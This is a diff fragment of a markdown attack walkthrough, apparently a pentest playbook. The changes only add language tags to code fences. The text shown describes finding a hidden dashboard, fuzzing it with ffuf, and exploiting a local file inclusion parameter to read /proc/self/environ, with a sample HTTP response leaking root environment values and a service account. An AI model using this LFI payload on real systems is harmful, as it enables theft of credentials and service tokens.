@@ -38,7 +38,7 @@ default → miss accessible paths.
 
 ### Step 2: Discover debug or internal dashboard
 
-```
+```text
 https://target.example.com/<discovered-dir>/
 ```
 
@@ -53,7 +53,7 @@ ffuf -w ./wordlist.txt -u https://target.example.com/<discovered-dir>/FUZZ \
 
 ### Step 4: Exploit LFI parameter
 
-```
+```text
 # Process environment — leaks secrets, credentials, service tokens
 https://target.example.com/<discovered-dir>/<sub-dir>?file=/proc/self/environ
 
@@ -70,7 +70,7 @@ GET /<discovered-dir>/<sub-dir>?file=/proc/self/environ HTTP/1.1
 Host: target.example.com
 ```
 
-```
+```http
 HTTP/1.1 200 OK
 HOME=/root
 SERVICE_ACCOUNT=internal-svc-account@example.iam
